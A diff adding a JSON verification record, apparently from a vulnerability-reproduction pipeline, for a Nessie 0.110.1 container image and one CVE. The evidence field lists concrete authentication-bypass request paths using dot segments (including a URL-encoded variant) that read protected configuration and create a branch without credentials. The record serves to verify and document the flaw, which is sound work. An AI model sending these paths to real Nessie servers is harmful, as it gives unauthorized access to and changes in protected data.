@@ -1,0 +1,41 @@
+{
+  "schema": 1,
+  "software": "Nessie",
+  "version": "0.110.1",
+  "image": {
+    "tag": "nessie:0.110.1",
+    "digest": "sha256:6aa993baab3f8a1837ae98f8169050319789933218b44aa0b0502355a21ff6dc",
+    "role": "repro",
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 563011014,
+      "after_bytes": 516767554,
+      "methods": [
+        "multi-stage-build",
+        "slim-runtime-debian-bookworm-slim",
+        "copy-jdk-from-jre-image",
+        "non-root-user",
+        "jar-copied-with-chown-single-layer"
+      ],
+      "verified_digest": "sha256:6aa993baab3f8a1837ae98f8169050319789933218b44aa0b0502355a21ff6dc"
+    },
+    "tar_sha256": "8ed9f77e1ecf79928aa7404c7dfb9f056e0573bca446852401df812cf8c8013a",
+    "tar_bytes": 520080384
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-162432",
+      "title": "Nessie 0.110.1 NessieAuthMechanism 用原始请求路径匹配匿名前缀，点段路径绕过认证访问受保护 REST API",
+      "verdict": "PASS",
+      "evidence": "Nessie 0.110.1 auth enabled: unauthenticated GET /api/v2/config=401 and POST/GET /api/v2/trees=401 (controls), but dot-segment paths bypass NessieAuthMechanism: GET /nessie-openapi/../api/v2/config returned 200 with protected config JSON (defaultBranch/specVersion), GET /tree/../api/v2/trees returned the protected references list, and POST /tree/../api/v2/trees created branch bypass-branch-RV-7c605ef72a1c802f502023b5 unauthenticated (HTTP 200); encoded /nessie-openapi/%2e%2e/api/v2/config also 200",
+      "poc": "poc/cve-2026-162432.py",
+      "report": "REPORT-CVE-2026-162432.md",
+      "verified_on": "sha256:6aa993baab3f8a1837ae98f8169050319789933218b44aa0b0502355a21ff6dc",
+      "verified_at": "2026-12-30T13:21:19Z",
+      "nonce": "RV-7c605ef72a1c802f502023b5",
+      "pcap": "evidence/CVE-2026-162432.pcap",
+      "pcap_sha256": "05f340acd73dc1459f0f0117de6d4c55e6583e9751e328dba1ade4f60fb81a0a",
+      "pcap_packets": 280
+    }
+  ]
+}
